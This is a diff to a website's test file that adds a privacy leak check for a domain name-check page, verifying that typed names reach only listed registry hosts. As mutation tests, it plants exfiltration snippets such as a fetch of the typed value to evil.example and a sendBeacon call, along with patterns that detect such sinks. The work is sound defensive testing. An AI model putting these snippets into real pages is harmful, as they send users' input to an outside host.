@@ -1157,11 +1157,40 @@ check("domain page without a preview: no preview section", !m.domainPageHTML({ c
   );
   // /name-check (pages/name-check.ts): what it looked at and what not, never "free to use"; asks only the registries; linked from /domains
   const nc = m.GUIDE_PAGES["/name-check"];
+  // "We don't get the names you check", here and in the privacy texts: the
+  // only requests are the registries' look-ups and the footer's star count,
+  // and without JavaScript the form has no field to send
+  const NC_HOSTS = ["rdap.verisign.com", "rdap.verisign.com", "rdap.publicinterestregistry.org", "rdap.gmoregistry.net", "rdap.identitydigital.services", "rdap.radix.host"];
+  const ncLeaks = (html) => {
+    const js = [...html.matchAll(/<script(?![^>]*ld\+json)[^>]*>([\s\S]*?)<\/script>/g)].map((x) => x[1]).join("\n");
+    const ends = JSON.parse(js.match(/var ENDS = (\[\[.*?\]\]);/)?.[1] || "[]");
+    const calls = [...js.matchAll(/\bfetch\(\s*([^,)]*)/g)].map((x) => x[1].trim());
+    return [
+      ends.map((e) => new URL(e[1]).host).join() !== NC_HOSTS.join() && "a registry that isn't on the list",
+      calls.some((x) => x !== "rdap + name" && !/^["']\/api\/github-stars["']$/.test(x)) && "another request",
+      !calls.includes("rdap + name") && "no look-up found: this check reads nothing",
+      /sendBeacon|XMLHttpRequest|WebSocket|EventSource|new Image|\.src\s*=|import\(/.test(js) && "another way to send",
+      /innerHTML|outerHTML|insertAdjacentHTML|document\.write|createContextualFragment/.test(js) && "HTML from text",
+      [...html.matchAll(/<input\b[^>]*id="nc-name"[^>]*>/g)].some((x) => /\sname=/.test(x[0])) && "the field has a name: sent in our address without JavaScript",
+      !/<input\b[^>]*id="nc-name"/.test(html) && "no field found"
+    ].filter(Boolean);
+  };
+  for (const [what, from, to] of [
+    ["a beacon", "var known = {}", 'navigator.sendBeacon("/api/x", u.value); var known = {}'],
+    ["a fetch elsewhere", "var known = {}", 'fetch("https://evil.example/" + u.value); var known = {}'],
+    ["another registry", "https://rdap.gmoregistry.net", "https://evil.example"],
+    ["a named field", 'id="nc-name"', 'id="nc-name" name="q"'],
+    ["HTML from the name", "var known = {}", "out.outerHTML = u.value; var known = {}"]
+  ]) check(`/name-check: the leak check notices ${what}`, nc.includes(from) && ncLeaks(nc.replace(from, to)).length > 0);
+  for (const f of ["privacy.html", "privacy-2027-02-01.html"]) {
+    const p = readFileSync(join(root, "public", f), "utf8");
+    check(`${f}: the name check: the registries get the name and the IP address; the op_name cookie`, p.includes("Domain registries, on our name check") && p.includes("the name you typed and your IP address") && p.includes("op_name, at most 1 day"));
+  }
   check(
     "/name-check: says what it didn't check, the price's date and that a registration isn't a right to the name; never that a name is free to use; no HTML from what is typed; in the sitemap; linked from /domains",
     ["We didn't check these:", "Not at trademarks, company registers or social media.", "Prices of ", "without VAT", "we don't get the name", "?ref=name-check", "?ref=name-ai"].every((t) => nc.includes(t)) &&
       !/free to use|available to use|trademark is (clear|free)|legally available/i.test(nc) &&
-      !/innerHTML|insertAdjacentHTML|document\.write|fetch\("\/(?!api\/github-stars)/.test(nc) &&
+      ncLeaks(nc).length === 0 &&
       m.SITE_PATHS.includes("/name-check") &&
       m.GUIDE_PAGES["/domains"].includes('href="/name-check"')
   );
